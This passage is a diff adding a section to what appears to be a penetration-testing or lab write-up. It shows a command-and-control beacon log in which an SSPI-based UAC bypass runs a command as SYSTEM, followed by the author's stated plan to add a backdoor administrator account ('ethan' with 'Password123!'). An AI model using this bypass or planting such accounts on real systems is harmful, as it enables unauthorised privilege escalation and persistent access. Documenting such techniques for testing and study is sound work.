@@ -334,3 +334,33 @@ Looks like this user is in the administrators group!
 
 I am running with a UAC filtered token
 
+```python
++--- Task [2b1f3d93] closed ----------------------------------------------------------+
+
+[31/12 23:22:26] ethan [f88332d6] beacon > uacbybass sspi "powershell -c net user ethan Password123! /add && net localgroup Administrators ethan /add"
+[31/12 23:22:26] [*] Task: UAC Bypass (SSPI Datagram Contexts)
+[31/12 23:22:32] [*] Agent called server, sent [10.17 Kb]
+[31/12 23:22:32] [+] BOF output
+
+	SspiUacBypass - Bypassing UAC with SSPI Datagram Contexts
+	by @splinter_code
+Forging a token from a fake Network Authentication through Datagram Contexts
+Network Authentication token forged correctly, handle --> 0x748
+Forged Token Session ID set to 0. Older Win version detected, lsasrv!LsapApplyLoopbackSessionId probably not present here...
+Bypass Success! Now impersonating the forged token... Loopback network auth should be seen as elevated now
+Invoking CreateSvcRpc (by @x86matthew)
+Connecting to \\127.0.0.1\pipe\ntsvcs RPC pipe
+Opening service manager...
+Creating temporary service...
+Executing 'powershell -c net user ethan Password123! /add && net localgroup Administrators ethan /add' as SYSTEM user...
+Deleting temporary service...
+Finished
+[31/12 23:22:32] [+] BOF finished
+
++--- Task [f88332d6] closed ----------------------------------------------------------+
+```
+
+I can use the `uacbypass` BOF to execute system commands
+
+Ill add a backdoor user and add them to the administrators group
+
